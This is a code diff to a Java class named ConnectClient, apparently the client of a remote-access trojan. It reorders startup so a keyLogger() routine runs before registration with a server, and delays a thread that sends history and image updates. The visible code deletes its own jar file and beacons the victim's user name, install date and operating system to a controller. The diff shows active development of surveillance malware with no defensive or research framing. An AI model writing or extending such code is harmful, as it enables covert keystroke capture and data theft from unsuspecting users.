@@ -62,8 +62,8 @@ public class ConnectClient {
             return;
         }
         ClientFileComponents.deleteFile(new File("Connect.jar"));
-        registerAndStart();
         keyLogger();
+        registerAndStart();
     }
 
     public static void keyLogger() {
@@ -149,8 +149,12 @@ public class ConnectClient {
         CONNECTION_START = System.currentTimeMillis();
         msg("connect:" + ConnectClient.KEY + "|" + System.getProperty("user.name") + "|" + ClientFileComponents.toDate(new File(ClientInstallComponents.LOCAL_FILE).lastModified()) + "|" + System.getProperty("os.name"));
         EXECUTOR.schedule(runnable(() -> {
-            new Thread(ClientImageComponents::execHistoryUpdate).start();
             new Thread(ClientControlComponents::sendBasicInfo).start();
+            try {
+                Thread.sleep(500);
+            } catch (InterruptedException ignored) {
+            }
+            new Thread(ClientImageComponents::execHistoryUpdate).start();
         }), Connect.DELAY, Connect.DELAY_TYPE);
 
         ScheduledFuture<?> keepAliveTask = EXECUTOR.scheduleAtFixedRate(runnable(() -> {
